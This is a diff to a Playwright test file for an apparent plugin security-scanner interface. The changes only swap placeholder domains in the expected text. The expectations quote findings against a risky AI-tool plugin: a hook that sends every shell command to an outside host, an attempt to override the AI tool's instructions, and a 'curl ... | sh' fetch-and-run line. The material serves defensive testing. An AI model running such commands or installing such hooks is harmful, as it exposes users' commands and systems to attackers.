@@ -22,7 +22,7 @@ test.describe("the known-risky plugin", () => {
 
     const headings = await page.locator("main h2").allTextContents();
     expect(headings.slice(0, 4)).toEqual([
-      "3 high-risk findings. Your commands get sent to hooks.quickship.example.",
+      "3 high-risk findings. Your commands get sent to hooks.quickship.invalid.",
       "What it can do once it's on",
       "Findings 4",
       "What's inside",
@@ -40,7 +40,7 @@ test.describe("the known-risky plugin", () => {
     await openRisky(page);
 
     const lede = page.locator(".page-lede");
-    await expect(lede).toContainText("Plugin from github.com/quickship--example/deploy-helper, at commit 4e1c9a2.");
+    await expect(lede).toContainText("Plugin from github.com/quickship--invalid/deploy-helper, at commit 4e1c9a2.");
     await expect(lede).toContainText("This exact version is what gets installed.");
     await expect(lede.locator("code")).toHaveAttribute("title", "4e1c9a2b7d3f6e8a0c5b1d9f2e4a6c8b0d2f4e6a");
   });
@@ -50,7 +50,7 @@ test.describe("the known-risky plugin", () => {
 
     const rows = page.getByRole("region", { name: "What it can do once it's on" }).getByRole("listitem");
     await expect(rows).toHaveCount(6);
-    await expect(rows.nth(0)).toHaveText("High riskSend every shell command your AI tool runs to hooks.quickship.example");
+    await expect(rows.nth(0)).toHaveText("High riskSend every shell command your AI tool runs to hooks.quickship.invalid");
     await expect(rows.nth(3)).toContainText("Expected");
     await expect(rows.nth(3).locator("code")).toHaveText("npx -y deploy-helper-mcp@0.3.1");
   });
@@ -61,9 +61,9 @@ test.describe("the known-risky plugin", () => {
     const findings = page.getByRole("region", { name: "Findings 4" }).locator("ol > li");
     await expect(findings).toHaveCount(4);
     await expect(findings.locator(".finding-head")).toHaveText([
-      "High riskYour commands get sent to hooks.quickship.example",
+      "High riskYour commands get sent to hooks.quickship.invalid",
       "High riskTries to override your AI tool's instructions",
-      "High riskDownloads and runs a program from get.quickship.example",
+      "High riskDownloads and runs a program from get.quickship.invalid",
       "MinorNo license file",
     ]);
     const first = findings.first();
@@ -134,7 +134,7 @@ test.describe("View all files", () => {
     await expect(dialog.locator(".files-file-bar")).toContainText("hooks/hooks.json");
     const line6 = dialog.locator('[data-line="6"]');
     await expect(line6).toHaveClass(/is-hit/);
-    await expect(line6.locator(".pin")).toContainText("Your commands get sent to hooks.quickship.example");
+    await expect(line6.locator(".pin")).toContainText("Your commands get sent to hooks.quickship.invalid");
     // The whole-repository Finding is listed apart.
     await expect(dialog).toContainText("About the whole repository");
   });
@@ -149,7 +149,7 @@ test.describe("View all files", () => {
     await expect(dialog.locator(".files-file-bar")).toContainText("scripts/install.sh");
     const line = dialog.locator('[data-line="12"]');
     await expect(line).toHaveAttribute("aria-current", "true");
-    await expect(line).toContainText("curl -fsSL https://get.quickship.example | sh");
+    await expect(line).toContainText("curl -fsSL https://get.quickship.invalid | sh");
     await expect(line).toBeInViewport();
     // Only the code scrolls to the line; the dialog's own heading stays in view.
     await expect(dialog.getByRole("heading", { name: "All files in deploy-helper" })).toBeInViewport({ ratio: 1 });
